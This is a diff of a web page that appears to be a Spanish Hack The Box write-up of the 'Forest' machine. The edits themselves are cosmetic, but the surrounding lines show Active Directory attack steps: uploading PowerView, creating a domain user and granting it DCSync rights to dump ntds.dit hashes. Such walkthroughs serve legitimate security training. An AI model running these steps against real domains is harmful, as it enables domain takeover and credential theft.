@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -335,7 +334,7 @@ INFO: Done in 00M 52S</span>
 <a href="/hackthebox/forest/1.png" target="_blank"><div><p><img src="/hackthebox/forest/1.png"></p></div></a>   
 
 <p class="plain-text">Iniciamos subiendo el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView</a> con la función upload e importandolo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-alfresco\Documents> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\Users\svc-alfresco\Documents\PowerView.ps1  
@@ -349,7 +348,7 @@ PS C:\Users\svc-alfresco\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que nuestro usuario pertenece a <code class="language-plaintext highlighter-rouge">Account Operators</code> creamos un usuario <code class="language-plaintext highlighter-rouge">pwned</code> con a nivel de dominio y lo agregamos al grupo <code class="language-plaintext highlighter-rouge">Exchange Windows Permissions</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-alfresco\Documents> </span><span class="am">net </span><span class="p">user pwned password123# /add /domain
 The command completed successfully.
 
@@ -360,7 +359,7 @@ PS C:\Users\svc-alfresco\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Definimos las credenciales de <code class="language-plaintext highlighter-rouge">pwned</code> y con <code class="language-plaintext highlighter-rouge">Add-DomainObjectAcl</code> le otorgamos el permiso para hacer un <code class="language-plaintext highlighter-rouge">DCSync</code> para poder obtener los hashes del <code class="language-plaintext highlighter-rouge">ntds.dit</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc-alfresco\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'password123#' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\svc-alfresco\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'htb.local\pwned'</span><span class="c1">, </span><span class="ve">$SecPassword</span><span class="p">)
 PS C:\Users\svc-alfresco\Documents> </span><span class="am">Add-DomainObjectAcl </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="c1"> -TargetIdentity </span><span class="az">'htb.local\Domain Admins' </span><span class="c1">-PrincipalIdentity </span><span class="p">pwned </span><span class="c1">-Rights </span><span class="p">DCSync  
